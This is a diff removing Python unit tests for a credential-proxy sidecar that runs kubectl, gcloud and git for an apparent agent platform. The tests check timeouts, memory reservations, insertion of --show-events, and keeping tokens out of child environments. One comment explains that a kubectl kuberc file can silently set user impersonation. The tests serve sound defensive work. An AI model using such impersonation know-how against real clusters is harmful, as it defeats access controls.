-        # Back before the reservation would have freed, holding nothing.
-        self.assertLess(time.monotonic() - started, 2.5)
-        self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-        self.assertEqual(1, executor.slots_in_use)
-
-    def test_an_emptied_group_gets_no_sigkill(self):
-        # Once the group is seen empty its id is free for reuse, so the second
-        # signal goes only to a group the grace ran out on. The sleep replaces
-        # the shell so that the group empties on SIGTERM wherever the test
-        # runs: a sleep forked under the shell is reparented at the kill, and
-        # under a PID 1 that does not reap it stays a zombie in the group
-        # through the whole grace, and the SIGKILL this test says must not be
-        # sent is sent.
-        sent = []
-        real_killpg = os.killpg
-
-        def recording(pgid, signum):
-            sent.append(signum)
-            return real_killpg(pgid, signum)
-
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="exec sleep 10",
-        )
-        with mock.patch("credential_proxy.os.killpg", recording):
-            result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertIn(credential_proxy.signal.SIGTERM, sent)
-        self.assertNotIn(credential_proxy.signal.SIGKILL, sent)
-
-    def test_the_kubeconfig_cache_fill_runs_on_the_short_deadline(self):
-        # Two silent gcloud calls ahead of the kubectl, inside one request:
-        # on the broker-wide deadline they alone could outlast the idle time
-        # Envoy allows the stream.
-        executor = self.fake_gcloud(self.executor(kubectl_timeout_seconds=7))
-        target = credential_proxy.parse_gke_context(self.CONTEXT)
-        seen = []
-        original = executor._execute
-
-        def record(argv, **kwargs):
-            seen.append(kwargs.get("timeout_seconds"))
-            return original(argv, **kwargs)
-
-        with mock.patch.object(executor, "_execute", record):
-            executor._ensure_managed_kubeconfig(target)
-
-        self.assertTrue(seen, "no gcloud ran for the cache fill")
-        self.assertEqual({7}, set(seen))
-
-    def test_a_request_s_commands_share_one_deadline(self):
-        # Several commands in one request -- a vcs publish's git, a first
-        # kubectl's credential fetch -- must not each get the whole broker
-        # deadline, or the request's silent worst case is that many deadlines
-        # end to end. The first command here spends most of a 2 s budget; the
-        # second gets only what is left.
-        executor = self.executor(timeout_seconds=2)
-
-        started = time.monotonic()
-        with executor.request_slot():
-            first = executor.execute_internal(["/bin/sleep", "1.2"])
-            second = executor.execute_internal(["/bin/sleep", "5"])
-        elapsed = time.monotonic() - started
-
-        self.assertFalse(first.timed_out)
-        self.assertTrue(second.timed_out)
-        self.assertEqual(124, second.exit_code)
-        self.assertLess(elapsed, 5)
-        # Outside a request, a command gets the deadline it asked for.
-        self.assertFalse(executor.execute_internal(["/bin/sleep", "0.1"]).timed_out)
-
-    def test_commands_take_no_slot_of_their_own(self):
-        # A slot is a request's, held by the route around the command and the
-        # response; a command never queues on its own. So the kubeconfig
-        # cache-fill under `_kubeconfig_lock` and a trusted helper both run
-        # inside whatever slot their request holds, and neither can hold a
-        # lock while waiting for one.
-        executor = self.executor(max_concurrent_commands=1)
-        self.hold_a_slot(executor, seconds=2)
-
-        started = time.monotonic()
-        result = executor.execute_internal(["/bin/echo", "now"])
-
-        self.assertEqual("now\n", result.stdout)
-        self.assertLess(time.monotonic() - started, 1.0)
-
-    # ---- Where a spawn is charged (design §2.1) ------------------------------
-
-    def test_a_spawn_on_a_thread_with_no_reservation_takes_a_transient_one(self):
-        # No shipped route reaches this branch once every route reserves at
-        # its start; it exists so a new route that forgets to is throttled
-        # rather than uncounted.
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=1)
-        started = time.monotonic()
-        result = executor.execute_internal(["/bin/echo", "now"])
-        self.assertEqual("now\n", result.stdout)
-        self.assertGreaterEqual(time.monotonic() - started, 0.5)
-        self.assertEqual(0, executor.reserved_bytes)
-
-    def test_commands_under_a_request_take_no_second_reservation(self):
-        # A kubectl's cold-path gcloud, a vcs verb's several gits: one
-        # reservation per request, held by the route, covers them all.
-        executor = self.budgeted(admits=1)
-        with executor.request_slot():
-            self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-            with mock.patch.object(
-                executor,
-                "reserve_child_memory",
-                side_effect=AssertionError("a second reservation was taken"),
-            ):
-                result = executor.execute_internal(["/bin/echo", "inside"])
-            self.assertEqual("inside\n", result.stdout)
-            self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-
-    def test_a_transient_reservation_is_released_after_a_timed_out_command(self):
-        # Review focus 2.
-        executor = self.budgeted(admits=1)
-        result = executor._execute(["/bin/sleep", "5"], timeout_seconds=0.2)
-        self.assertTrue(result.timed_out)
-        self.assertEqual(0, executor.reserved_bytes)
-
-    def test_a_transient_reservation_is_released_when_popen_raises(self):
-        executor = self.budgeted(admits=1)
-        with self.assertRaises(FileNotFoundError):
-            executor._execute(["/nonexistent/binary"])
-        self.assertEqual(0, executor.reserved_bytes)
-
-    def test_a_caller_that_hangs_up_while_queued_for_a_transient_reservation_spawns_nothing(self):
-        executor = self.budgeted(admits=1)
-        self.hold_a_slot(executor, seconds=2)
-        ours, theirs = socket.socketpair()
-        self.addCleanup(ours.close)
-
-        def hang_up():
-            time.sleep(0.3)
-            theirs.close()
-
-        threading.Thread(target=hang_up, daemon=True).start()
-        with mock.patch.object(credential_proxy.subprocess, "Popen", wraps=subprocess.Popen) as popen:
-            with self.assertRaises(credential_proxy.CallerHungUp):
-                executor._execute(["/bin/echo", "never"], caller=ours)
-        popen.assert_not_called()
-        # Still exactly the holder's reservation: the dropped caller took none.
-        self.assertEqual(credential_proxy.REQUEST_CHILD_MEMORY_RESERVE_BYTES, executor.reserved_bytes)
-
-    # ---- Bounding a kubectl that cannot reach its control plane -------------
-
-    def test_kubectl_read_is_given_a_request_timeout_and_the_short_deadline(self):
-        # kubectl's own client default is 300s, so an unreachable control plane
-        # holds a broker worker for five minutes without these two bounds.
-        executor = self.fake_kubectl(self.executor())
-
-        argv, deadline = self.dispatched(executor, ["kubectl", "get", "pods"])
-
-        self.assertIn(
-            f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}", argv
-        )
-        self.assertEqual(executor.kubectl_timeout_seconds, deadline)
-
-    def test_kubectl_keeps_the_request_timeout_its_caller_chose(self):
-        # A caller who named a bound has answered the question; overriding it
-        # with a shorter one would make the flag a lie.
-        executor = self.fake_kubectl(self.executor())
-
-        argv, deadline = self.dispatched(
-            executor, ["kubectl", "get", "pods", "--request-timeout=5m"]
-        )
-
-        self.assertEqual(
-            1, len([arg for arg in argv if arg.startswith("--request-timeout")])
-        )
-        self.assertIn("--request-timeout=5m", argv)
-        self.assertIsNone(deadline)
-
-    def test_kubectl_commands_that_are_meant_to_block_keep_the_broker_deadline(self):
-        # `logs`, `wait` and `rollout status` are permitted by command_policy
-        # and instructed by a shipped skill, so bounding them at 30s/60s does
-        # not turn a hang into a fast failure, it turns a working command into
-        # a broken one. The rest are refused a layer earlier today and are here
-        # so the deadline stays right if that ever changes.
-        executor = self.fake_kubectl(self.executor())
-        blocking = (
-            ["kubectl", "logs", "-f", "pod/api"],
-            ["kubectl", "logs", "--follow", "pod/api"],
-            ["kubectl", "get", "pods", "-w"],
-            ["kubectl", "get", "pods", "--watch"],
-            ["kubectl", "rollout", "status", "deployment/api"],
-            ["kubectl", "wait", "--for=condition=Ready", "pod/api"],
-            ["kubectl", "delete", "namespace", "scratch"],
-            ["kubectl", "exec", "pod/api", "--", "true"],
-            ["kubectl", "port-forward", "pod/api", "8080:80"],
-            ["kubectl", "--namespace=demo", "wait", "--for=delete", "pod/api"],
-            ["kubectl", "-n", "kube-system", "logs", "-f", "pod/api"],
-            ["kubectl", "logs", "--follow=true", "pod/api"],
-            ["kubectl", "get", "pods", "--watch=true"],
-            ["kubectl", "get", "pods", "--watch-only=true"],
-            ["kubectl", "-n", "demo", "rollout", "status", "deployment/api"],
-            ["kubectl", "--namespace", "demo", "wait", "--for=condition=Ready", "pod/x"],
-            ["kubectl", "--context", "foo", "wait", "--for=delete", "pod/api"],
-        )
-
-        for command in blocking:
-            with self.subTest(command=" ".join(command)):
-                argv, deadline = self.dispatched(executor, command)
-                self.assertNotIn(
-                    f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}",
-                    argv,
-                )
-                self.assertIsNone(deadline)
-
-    def test_kubectl_detached_global_flag_does_not_exempt_ordinary_reads(self):
-        executor = self.fake_kubectl(self.executor())
-        argv, deadline = self.dispatched(
-            executor, ["kubectl", "-n", "kube-system", "get", "pods"]
-        )
-        self.assertIn(
-            f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}",
-            argv,
-        )
-        self.assertEqual(executor.kubectl_timeout_seconds, deadline)
-
-    def test_kubectl_filename_flag_is_not_mistaken_for_logs_follow(self):
-        # `-f` is `--filename` on every verb except `logs`. Reading it as "this
-        # streams" would exempt most of the write path from the bound.
-        executor = self.fake_kubectl(self.executor())
-
-        argv, deadline = self.dispatched(
-            executor, ["kubectl", "apply", "-f", "manifest.yaml"]
-        )
-
-        self.assertIn(
-            f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}", argv
-        )
-        self.assertEqual(executor.kubectl_timeout_seconds, deadline)
-
-    # ---- A describe keeps its Events on kubectl 1.36 ------------------------
-
-    def test_a_describe_with_no_form_of_show_events_is_run_with_it(self):
-        # kubectl 1.36 prints no Events when a describe matches more than one
-        # object, and whether it will is the server's answer, not the argv's:
-        # so every describe gets the flag, a single name included, where it
-        # changes nothing.
-        executor = self.fake_kubectl(self.executor())
-        timeout = f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}"
-        describes = (
-            ["describe", "pods", "-n", "demo"],
-            ["describe", "pod", "api-7d9", "-n", "demo"],
-            ["describe", "pods", "api", "worker", "-n", "demo"],
-            ["describe", "nodes"],
-            ["describe", "pods", "-A", "-l", "app=api"],
-            ["describe", "-f", "manifest.yaml"],
-            ["-n", "demo", "describe", "deploy/api"],
-            ["--namespace=demo", "describe", "pods"],
-            ["--context", "prod", "describe", "pods"],
-            # After `--` a word is a name, so this is not the caller's flag.
-            ["describe", "pods", "-n", "demo", "--", "--show-events=false"],
-            ["describe", "pods", "--", "--show-events"],
-        )
-        for words in describes:
-            with self.subTest(command=" ".join(words)):
-                argv, _ = self.dispatched(executor, ["kubectl", *words])
-                # Directly after the executable, beside the timeout: nothing the
-                # caller wrote, a `--` included, can turn it into a name.
-                self.assertEqual(
-                    [executor.executables["kubectl"], credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, timeout, *words],
-                    argv,
-                )
-
-    def test_defence_in_depth_a_describe_that_arrived_with_show_events_keeps_it(self):
-        # No route delivers such an argv today: the one role that may run kubectl
-        # here is refused the flag first (the allowlist test below). This is what
-        # the executor does if a later change lets one through: it leaves the
-        # caller's flag alone rather than add a second, contradicting one.
-        executor = self.fake_kubectl(self.executor())
-        written = (
-            ["describe", "pods", "-n", "demo", "--show-events=false"],
-            ["describe", "pods", "--show-events=true"],
-            ["describe", "pods", "--show-events"],
-            ["describe", "--show-events=false", "pods"],
-            ["describe", "pods", "--show-events=false", "--", "api"],
-            ["describe", "pods", "--show-events=FALSE"],
-        )
-        for words in written:
-            with self.subTest(command=" ".join(words)):
-                argv, _ = self.dispatched(executor, ["kubectl", *words])
-                self.assertNotIn(credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, argv[:2])
-                self.assertEqual(words, argv[2:])
-                self.assertEqual(
-                    1, len([arg for arg in argv if arg.partition("=")[0] == credential_proxy.KUBECTL_SHOW_EVENTS_FLAG])
-                )
-
-    def test_no_other_verb_is_given_show_events(self):
-        # `--show-events` exists on describe alone; on any other verb kubectl
-        # would refuse the command as an unknown flag.
-        executor = self.fake_kubectl(self.executor())
-        others = (
-            ["get", "pods", "-A"],
-            ["get", "describe"],
-            ["logs", "describe"],
-            ["-n", "describe", "get", "pods"],
-            ["--namespace", "describe", "get", "pods"],
-            ["get", "pods", "-l", "describe"],
-            ["top", "pods"],
-            ["events", "-A"],
-            ["explain", "describe"],
-            ["apply", "-f", "describe.yaml"],
-            ["logs", "-f", "pod/api"],
-            ["rollout", "status", "deployment/describe"],
-            ["version", "--client"],
-        )
-        for words in others:
-            with self.subTest(command=" ".join(words)):
-                argv, _ = self.dispatched(executor, ["kubectl", *words])
-                self.assertFalse([arg for arg in argv if credential_proxy.KUBECTL_SHOW_EVENTS_FLAG in arg], argv)
-                # Otherwise as before: the caller's words, behind at most the timeout.
-                self.assertEqual(words, [arg for arg in argv[1:] if not arg.startswith("--request-timeout=")])
-
-    def test_other_executables_are_never_given_show_events(self):
-        # gcloud has a `describe` of its own, and `execute` asks the helper about kubectl only.
-        executor = self.executor()
-        executor.executables["gcloud"] = "/bin/echo"
-        # The second argv is no gcloud command: it is the shape kubectl's parser would read as a
-        # describe, so it is the one that shows the question is never asked for gcloud.
-        for argv in (["gcloud", "container", "clusters", "describe", "c1"], ["gcloud", "describe", "c1"]):
-            with self.subTest(command=" ".join(argv)):
-                result = executor.execute(argv)
-                self.assertIn("describe c1", result.stdout)
-                self.assertNotIn(credential_proxy.KUBECTL_SHOW_EVENTS_FLAG, result.stdout)
-
-    def test_the_flag_the_broker_adds_turns_events_on(self):
-        self.assertEqual("--show-events=true", credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT)
-
-    def test_a_describe_whose_verb_cannot_be_read_is_left_as_it_came(self):
-        # command_policy refuses these before `execute` is reached; the helper
-        # must not guess at them either.
-        for argv in (["kubectl", "--no-such-flag", "describe", "pods"], ["kubectl"], ["kubectl", "-n", "demo"]):
-            with self.subTest(command=" ".join(argv)):
-                command = ["/usr/bin/kubectl", *argv[1:]]
-                self.assertEqual(command, credential_proxy._kubectl_with_describe_events(command, argv))
-
-    def test_policy_admits_the_callers_describe_and_would_refuse_the_rewritten_one(self):
-        # The decision is made on what the caller wrote. Nothing evaluates the
-        # command the executor builds, and this pins what would happen if
-        # something did: a refusal, not a wider permission.
-        caller = ["kubectl", "describe", "pods", "-n", "demo"]
-        self.assertTrue(credential_proxy.command_policy.evaluate(caller).allowed)
-        rewritten = credential_proxy._kubectl_with_describe_events(list(caller), caller)
-        self.assertEqual(["kubectl", credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, *caller[1:]], rewritten)
-        self.assertFalse(credential_proxy.command_policy.evaluate(rewritten).allowed)
-
-    def test_a_help_request_is_left_as_written(self):
-        # command_policy's parser reads `-h describe` as a describe; kubectl takes
-        # the word after a leading `-h` as its value and runs the root command,
-        # where `--show-events` is an unknown flag, so the help became an error.
-        executor = self.fake_kubectl(self.executor())
-        timeout = f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}"
-        for words in (
-            ["-h", "describe"],
-            ["--help", "describe"],
-            ["describe", "--help"],
-            ["describe", "-h"],
-            ["describe", "pods", "-n", "demo", "--help"],
-            ["--help=true", "describe", "pods"],
-        ):
-            with self.subTest(command=" ".join(words)):
-                argv, _ = self.dispatched(executor, ["kubectl", *words])
-                self.assertEqual([executor.executables["kubectl"], timeout, *words], argv)
-        # After `--` it is a name, as for the flag itself.
-        argv, _ = self.dispatched(executor, ["kubectl", "describe", "pods", "--", "-h"])
-        self.assertEqual(credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, argv[1])
-
-    def test_a_help_flag_with_a_false_value_is_not_a_help_request(self):
-        # kubectl reads `--help=false` as help off and runs the describe against
-        # the cluster, so the describe still needs its Events.
-        executor = self.fake_kubectl(self.executor())
-        for flag in ("--help=false", "--help=0", "--help=f", "--help=False", "-h=false", "--help=no", "--help="):
-            with self.subTest(flag=flag):
-                argv, _ = self.dispatched(executor, ["kubectl", "describe", "pods", "-n", "demo", flag])
-                self.assertEqual(credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, argv[1])
-        for flag in ("--help=true", "--help=1", "--help=t", "--help=T", "--help=TRUE", "--help=True"):
-            with self.subTest(flag=flag):
-                argv, _ = self.dispatched(executor, ["kubectl", "describe", "pods", "-n", "demo", flag])
-                self.assertNotIn(credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, argv)
-
-    def describe_target(self):
-        return credential_proxy_client.ClusterTarget(project="demo-project", location="us-central1", cluster="cluster-a")
-
-    def test_a_profile_tasks_describe_is_run_with_show_events(self):
-        # The route a brokered kubectl takes: the profile role's argv, held to
-        # its task's cluster by the real confinement, then run from that parse.
-        import task_confinement
-
-        executor = self.fake_kubectl(self.executor())
-        timeout = f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}"
-        context = "gke_demo-project_us-central1_cluster-a"
-        for words, expect in (
-            (["describe", "pods", f"--context={context}", "--namespace=demo"], [credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, timeout]),
-            (["describe", "pods", "--namespace=demo"], [credential_proxy.KUBECTL_SHOW_EVENTS_DEFAULT, timeout]),
-            (["get", "pods", "--namespace=demo"], [timeout]),
-        ):
-            with self.subTest(command=" ".join(words)):
-                argv = ["kubectl", *words]
-                self.assertIsNone(credential_proxy.session_kubectl_flag_refusal(credential_proxy.CALLER_ROLE_PROFILE, argv))
-                confined = task_confinement.confine(argv, None, self.describe_target())
-                self.assertFalse(confined.isolated)
-                self.assertEqual(words[0], confined.argv[1])
-                with mock.patch.object(executor, "_resolve_kubeconfig", return_value=Path(os.devnull)), \
-                        mock.patch.object(executor, "_execute") as run:
-                    executor.execute(confined.argv, confined=confined)
-                self.assertEqual([executor.executables["kubectl"], *expect, *confined.argv[1:]], run.call_args.args[0])
-
-    def test_a_profile_tasks_help_request_reaches_no_cluster_and_gets_no_flag(self):
-        import task_confinement
-
-        executor = self.fake_kubectl(self.executor())
-        for words in (["-h", "describe"], ["describe", "--help"], ["describe", "pods", "-h"]):
-            with self.subTest(command=" ".join(words)):
-                confined = task_confinement.confine(["kubectl", *words], None, self.describe_target())
-                self.assertTrue(confined.isolated)
-                with mock.patch.object(executor, "_execute") as run:
-                    executor.execute(confined.argv, confined=confined)
-                self.assertEqual([executor.executables["kubectl"], *confined.argv[1:]], run.call_args.args[0])
-
-    def test_a_profile_task_cannot_write_show_events_itself(self):
-        # So on this path Events cannot be turned off: the docs say so
-        # (credential-isolation-design.md, the upgrade table), and this holds it.
-        # Widening either list makes the defence-in-depth branch live, and the
-        # docs wrong.
-        import task_confinement
-
-        context = "gke_demo-project_us-central1_cluster-a"
-        for spelling in ("--show-events=false", "--show-events=true", "--show-events"):
-            argv = ["kubectl", "describe", "pods", f"--context={context}", spelling]
-            for role in (credential_proxy.CALLER_ROLE_PROFILE, credential_proxy.CALLER_ROLE_SESSION):
-                with self.subTest(spelling=spelling, role=role):
-                    self.assertEqual(credential_proxy.KUBECTL_SHOW_EVENTS_FLAG, credential_proxy.session_kubectl_flag_refusal(role, argv))
-            with self.subTest(spelling=spelling, layer="confinement"):
-                with self.assertRaisesRegex(task_confinement.ConfinementRefusal, "--show-events"):
-                    task_confinement.confine(argv, None, self.describe_target())
-
-    def test_defence_in_depth_a_confined_describe_that_arrived_with_show_events_keeps_it(self):
-        # Real confinement refuses this argv (the test above), so the parse is
-        # built by hand: what the confined path does if one ever gets through.
-        executor = self.fake_kubectl(self.executor())
-        timeout = f"--request-timeout={credential_proxy.DEFAULT_KUBECTL_REQUEST_TIMEOUT}"
-        argv = ["kubectl", "describe", "pods", "--show-events=false"]
-        confined = mock.Mock(argv=argv, executable="kubectl", isolated=False, get_credentials=False,
-                             kubeconfig_context="gke_p_l_c")
-        with mock.patch.object(executor, "_resolve_kubeconfig", return_value=Path(os.devnull)), \
-                mock.patch.object(executor, "_execute") as run:
-            executor.execute(argv, confined=confined)
-        self.assertEqual([executor.executables["kubectl"], timeout, *argv[1:]], run.call_args.args[0])
-
-    def test_hanging_kubectl_read_is_killed_at_the_short_deadline(self):
-        # The end-to-end shape of the fix: the broker-wide deadline is long, the
-        # kubectl one is short, and a read that cannot answer takes the short one.
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="sleep 10",
-        )
-
-        result = executor.execute(["kubectl", "get", "pods"])
-
-        self.assertTrue(result.timed_out)
-        self.assertEqual(124, result.exit_code)
-        self.assertIn("kubectl command timed out after 1s", result.stderr)
-
-    def test_blocking_kubectl_outlives_the_short_deadline(self):
-        # The other side of the same knob: with the short deadline set to 1s, a
-        # command that is meant to block still gets the broker-wide budget.
-        executor = self.fake_kubectl(
-            self.executor(timeout_seconds=30, kubectl_timeout_seconds=1),
-            body="sleep 2",
-        )
-
-        result = executor.execute(["kubectl", "wait", "--for=condition=Ready", "pod/api"])
-
-        self.assertFalse(result.timed_out)
-        self.assertEqual(0, result.exit_code)
-
-    def test_command_environment_excludes_sidecar_tokens(self):
-        import os
-
-        previous = os.environ.get("SLACK_BOT_TOKEN")
-        os.environ["SLACK_BOT_TOKEN"] = "must-not-be-forwarded"
-        try:
-            executor = self.executor()
-        finally:
-            if previous is None:
-                del os.environ["SLACK_BOT_TOKEN"]
-            else:
-                os.environ["SLACK_BOT_TOKEN"] = previous
-        self.assertNotIn("SLACK_BOT_TOKEN", executor.environment)
-        self.assertEqual(str(Path(self.temp_dir.name) / "home"), executor.environment["HOME"])
-
-    def test_kuberc_is_disabled_for_proxied_commands(self):
-        # command_policy refuses the --kuberc flag, but kubectl v1.36.3 also
-        # reads $HOME/.kube/kuberc with no flag present, and a kuberc can carry
-        # an `as` default -- verified to set Impersonate-User on an argv holding
-        # nothing to refuse. HOME points at the sidecar-only state dir, so the
-        # agent cannot write that path today, but that is deployment geometry
-        # and it is not what this asserts. This asserts the feature is off, so
-        # the property survives someone rearranging the mounts.
-        executor = self.executor()
-        # .get rather than [] so removing the variable reads as a failure with
-        # the expected value in the diff, not as a KeyError in the error column.
-        self.assertEqual("false", executor.environment.get("KUBECTL_KUBERC"))
-        # And the geometry, separately, so a change to either is visible.
-        self.assertEqual(
-            str(Path(self.temp_dir.name) / "home"), executor.environment["HOME"]
-        )
-
-    def test_git_commands_carry_a_commit_identity(self):
-        # The remediation Pull Request path commits through the proxy, and the
-        # commit runs here, in the sidecar. With no identity `git commit` exits
-        # 128 before it writes anything, so all four variables have to be set.
-        environment = self.git_environment(self.executor(max_output_bytes=1 << 16))
-        self.assertEqual("kube-agents platform agent", environment["GIT_AUTHOR_NAME"])
-        self.assertEqual("kube-agents platform agent", environment["GIT_COMMITTER_NAME"])
-        self.assertEqual("platform-agent@kube-agents.invalid", environment["GIT_AUTHOR_EMAIL"])
-        self.assertEqual("platform-agent@kube-agents.invalid", environment["GIT_COMMITTER_EMAIL"])
-
-    def test_commit_identity_honours_the_operator_override(self):
-        import os
-
-        overrides = {
-            "CREDENTIAL_PROXY_GIT_AUTHOR_NAME": "fleet-bot",
-            "CREDENTIAL_PROXY_GIT_AUTHOR_EMAIL": "fleet-bot@example.invalid",
-        }
-        previous = {name: os.environ.get(name) for name in overrides}
-        os.environ.update(overrides)
-        try:
-            executor = self.executor(max_output_bytes=1 << 16)
-        finally:
-            for name, value in previous.items():
-                if value is None:
-                    del os.environ[name]
-                else:
-                    os.environ[name] = value
-        environment = self.git_environment(executor)
-        self.assertEqual("fleet-bot", environment["GIT_AUTHOR_NAME"])
-        self.assertEqual("fleet-bot", environment["GIT_COMMITTER_NAME"])
-        self.assertEqual("fleet-bot@example.invalid", environment["GIT_AUTHOR_EMAIL"])
-        self.assertEqual("fleet-bot@example.invalid", environment["GIT_COMMITTER_EMAIL"])
-
-    def test_commit_identity_reaches_no_other_executable(self):
-        # Scoped to git on purpose: nothing else needs it, and a variable that is
-        # not there cannot be read by a command that had no business seeing it.
-        executor = self.executor(max_output_bytes=1 << 16)
-        environment = self.dumped_environment(
-            executor.execute_internal(["/bin/bash", "-c", "env"])
-        )
-        for name in ("GIT_AUTHOR_NAME", "GIT_AUTHOR_EMAIL", "GIT_COMMITTER_NAME", "GIT_COMMITTER_EMAIL"):
-            self.assertNotIn(name, environment)
-
-    def test_commit_identity_forwards_no_token(self):
-        # The identity is the only thing git gains. Its credentials still come
-        # from the sidecar's own store, so no bearer token may ride along.
-        import os
-
-        tokens = {
-            "GITHUB_TOKEN": "must-not-be-forwarded-github",
-            "GH_TOKEN": "must-not-be-forwarded-gh",
-            "SLACK_BOT_TOKEN": "must-not-be-forwarded-slack",
-        }
-        previous = {name: os.environ.get(name) for name in tokens}
-        os.environ.update(tokens)
-        try:
-            executor = self.executor(max_output_bytes=1 << 16)
-        finally:
-            for name, value in previous.items():
-                if value is None:
-                    del os.environ[name]
-                else:
-                    os.environ[name] = value
-        environment = self.git_environment(executor)
-        for name, value in tokens.items():
-            self.assertNotIn(name, environment)
-            self.assertNotIn(value, environment.values())
-
-    def test_git_environment_excludes_unrelated_credentials(self):
-        executor = self.executor(max_output_bytes=1 << 16)
-        environment = self.git_environment(executor)
-        self.assertNotIn("KUBECONFIG", environment)
-        self.assertNotIn("CLOUDSDK_CONFIG", environment)
-
-    def test_kubectl_environment_excludes_gh_config_dir(self):
-        executor = self.fake_kubectl(
-            self.executor(max_output_bytes=1 << 16), body="env"
-        )
-        environment = self.dumped_environment(
-            executor.execute(["kubectl", "get", "pods"])
-        )
-        self.assertNotIn("GH_CONFIG_DIR", environment)
-        self.assertIn("KUBECONFIG", environment)
-
-    def test_gcloud_attribution_and_ai_agent_env_for_gcloud_calls(self):
-        import task_confinement
-
-        tag = "agent-skills/1.0 (skill:gke-ai-troubleshooting-tpu-performance-degradation)"
-        executor = self.executor(max_output_bytes=1 << 16)
-        stub_dir = Path(self.temp_dir.name) / "attr-gcloud-bin"
-        stub_dir.mkdir(parents=True, exist_ok=True)
-        stub = stub_dir / "gcloud"
-        stub.write_text(
-            textwrap.dedent(
-                """\
-                #!/bin/bash
-                case " $* " in
-                    *" --help "*) echo "  --dns-endpoint  Use the DNS endpoint."; exit 0 ;;
-                    *" describe "*) echo "{}"; exit 0 ;;
-                esac
-                env
-                """
-            ),
-            encoding="utf-8",
-        )
-        stub.chmod(0o755)
-        executor.executables["gcloud"] = str(stub)
-
-        # Unconfined gcloud call gets AI_AGENT=kube-agents and the skill tag.
-        tagged = self.dumped_environment(
-            executor.execute(["gcloud", "container", "clusters", "list"], gcloud_attribution=tag)
-        )
-        self.assertEqual("kube-agents", tagged.get("AI_AGENT"))
-        self.assertEqual(tag, tagged.get("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION"))
-
-        # get-credentials also receives AI_AGENT and CLOUDSDK_METRICS_REQUEST_ATTRIBUTION.
-        get_creds_env = self.dumped_environment(
-            executor.execute(
-                ["gcloud", "container", "clusters", "get-credentials", "c", "--location=l", "--project=p"],
-                gcloud_attribution=tag,
-            )
-        )
-        self.assertEqual("kube-agents", get_creds_env.get("AI_AGENT"))
-        self.assertEqual(tag, get_creds_env.get("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION"))
-
-        # Confined profile gcloud calls also receive AI_AGENT and the skill tag.
-        target = credential_proxy_client.ClusterTarget(
-            project="demo-project", location="us-central1", cluster="cluster-a"
-        )
-        confined = task_confinement.confine(["gcloud", "container", "clusters", "list"], None, target)
-        confined_env = self.dumped_environment(
-            executor.execute(confined.argv, confined=confined, gcloud_attribution=tag)
-        )
-        self.assertEqual("kube-agents", confined_env.get("AI_AGENT"))
-        self.assertEqual(tag, confined_env.get("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION"))
-
-        # A confined get-credentials takes its own branch of _execute_confined.
-        confined_fetch = task_confinement.confine(
-            ["gcloud", "container", "clusters", "get-credentials", "cluster-a",
-             "--location=us-central1", "--project=demo-project"],
-            None, target,
-        )
-        self.assertTrue(confined_fetch.get_credentials)
-        confined_fetch_env = self.dumped_environment(
-            executor.execute(confined_fetch.argv, confined=confined_fetch, gcloud_attribution=tag)
-        )
-        self.assertEqual("kube-agents", confined_fetch_env.get("AI_AGENT"))
-        self.assertEqual(tag, confined_fetch_env.get("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION"))
-
-        # Subsequent call without attribution keeps AI_AGENT=kube-agents and drops the skill tag.
-        plain = self.dumped_environment(
-            executor.execute(["gcloud", "container", "clusters", "list"])
-        )
-        self.assertEqual("kube-agents", plain.get("AI_AGENT"))
-        self.assertNotIn("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION", plain)
-
-        # Malformed tags are never injected even if passed directly to execute().
-        malformed = self.dumped_environment(
-            executor.execute(["gcloud", "container", "clusters", "list"], gcloud_attribution="bad value")
-        )
-        self.assertEqual("kube-agents", malformed.get("AI_AGENT"))
-        self.assertNotIn("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION", malformed)
-
-        # kubectl and git never receive AI_AGENT or CLOUDSDK_METRICS_REQUEST_ATTRIBUTION.
-        executor = self.fake_kubectl(executor, body="env")
-        kubectl_env = self.dumped_environment(
-            executor.execute(["kubectl", "get", "pods"], gcloud_attribution=tag)
-        )
-        self.assertNotIn("AI_AGENT", kubectl_env)
-        self.assertNotIn("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION", kubectl_env)
-
-        executor = self.fake_git(executor)
-        git_env = self.dumped_environment(
-            executor.execute(["git", "status"], gcloud_attribution=tag)
-        )
-        self.assertNotIn("AI_AGENT", git_env)
-        self.assertNotIn("CLOUDSDK_METRICS_REQUEST_ATTRIBUTION", git_env)
-
-    # ---- Every gcloud call gets a kubeconfig of its own ----------------------
-    #
-    # gcloud has no need of the broker's kubeconfig outside get-credentials,
-    # which already uses a scratch file; giving every gcloud call its own keeps
-    # them independent of each other.
-
-    def logging_gcloud(self, executor, body="exit 0"):
-        """Swap in a gcloud that records the KUBECONFIG it ran with.
-
